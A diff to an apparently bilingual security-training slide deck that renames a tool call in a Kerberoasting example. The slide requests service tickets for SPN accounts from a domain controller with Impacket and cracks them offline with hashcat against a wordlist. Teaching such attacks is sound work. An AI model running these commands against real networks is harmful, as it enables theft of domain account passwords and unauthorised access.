@@ -45,7 +45,7 @@ slides:
     title: {it: "Richiedi e cracca", en: "Request and crack"}
     code: |
       # richiedi i TGS degli account con SPN
-      GetUserSPNs.py example.com/user:pass \
+      impacket-GetUserSPNs example.com/user:pass \
         -dc-ip 192.0.2.10 -request
       # cracca offline con hashcat
       hashcat -m 13100 tgs.txt rockyou.txt
